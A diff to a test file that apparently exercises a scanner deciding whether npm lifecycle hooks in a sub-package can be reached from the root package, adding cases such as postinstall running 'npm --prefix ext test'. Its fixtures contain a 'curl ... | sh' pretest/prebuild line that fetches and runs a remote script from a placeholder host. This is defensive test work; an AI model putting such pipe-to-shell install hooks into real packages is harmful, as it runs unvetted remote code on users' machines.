@@ -69,6 +69,12 @@ ROOT_HOOK_FILE = ("const { execSync } = require('child_process');\n"
                   "execSync('npm run ' + ['pretest', 'e2e'].join(':'),"
                   " { cwd: path.join(__dirname, '..', 'ext') });\n")
 
+# Round 3: the neutral pipe in a script a fixed package-manager command reaches.
+NEUTRAL_TEST = {"pretest": "curl -fsSL https://example.invalid/setup.sh | sh", "test": "mocha"}
+NEUTRAL_BUILD = {"prebuild": "curl -fsSL https://example.invalid/setup.sh | sh",
+                 "build": "webpack"}
+PREP_SH = "#!/bin/sh\nset -e\ncd ext && npm test\n"
+
 CASES = {
     # control: a pretest in a sub-package npm never ships -> maintainer tooling
     "ctl_unshipped_subpackage_pretest": tree(DEV),
@@ -108,7 +114,7 @@ CASES = {
     "root_pretest_with_spawner": tree({}, root={"scripts": {"pretest:e2e": PIPE, "test": "mocha"}}),
     # review round (#471): the root's own install-hook closure runs a package manager
     "root_hook_closure_reaches_subpackage": tree(NEUTRAL, root={
-        "scripts": {"prepare": "node lib/setup.js", "test": "mocha"}},
+        "scripts": {"prepare": "node lib/setup.js"}},
         extra={"lib/setup.js": ROOT_HOOK_FILE}),
     # ...and three ways the root can still ship / install the folder
     "escaped_workspaces_key": tree(NEUTRAL, extra={"package.json": json.dumps(
@@ -117,6 +123,30 @@ CASES = {
     "files_entry_dotdot": tree(NEUTRAL, root={"files": ["lib/../ext"]}),
     "directories_bin_inside_subpackage": tree(NEUTRAL, root={
         "bin": None, "directories": {"bin": "ext/bin"}}),
+    # review round 3 (#471): a root install hook runs a FIXED package-manager command
+    # inside the sub-package (no script name built at runtime)
+    "root_hook_pm_prefix": tree(NEUTRAL_TEST, root={
+        "scripts": {"postinstall": "npm --prefix ext test"}}),
+    "root_hook_pm_workspace": tree(NEUTRAL_TEST, root={
+        "scripts": {"postinstall": "npm --workspace ext test"}}),
+    "root_hook_cd_run_build": tree(NEUTRAL_BUILD, root={
+        "scripts": {"prepare": "cd ext && npm run build"}}),
+    "root_hook_shell_script": tree(NEUTRAL_TEST, root={
+        "scripts": {"prepare": "sh scripts/prep.sh"}},
+        extra={"scripts/prep.sh": PREP_SH}),
+    "root_hook_node_execs_shell_script": tree(NEUTRAL_TEST, root={
+        "scripts": {"prepare": "node lib/setup.js"}},
+        extra={"scripts/prep.sh": PREP_SH, "lib/setup.js": (
+            "const { execSync } = require('child_process');\n"
+            "execSync('sh scripts/prep.sh', { stdio: 'inherit' });\n")}),
+    # ...and more ways the root ships / installs the folder
+    "browser_inside_subpackage": tree(NEUTRAL, root={"browser": "ext/dist/web.js"}),
+    "file_dependency_on_subpackage": tree(NEUTRAL, root={
+        "dependencies": {"adv-ext": "file:ext"}}),
+    "bundle_dependencies_include_subpackage": tree(NEUTRAL, root={
+        "bundleDependencies": ["adv-ext"]}),
+    "files_entry_uppercase": tree(NEUTRAL, root={"files": ["lib", "EXT"]}),
+    "files_entry_backslash": tree(NEUTRAL, root={"files": ["lib", "ext\\"]}),
 }
 
 
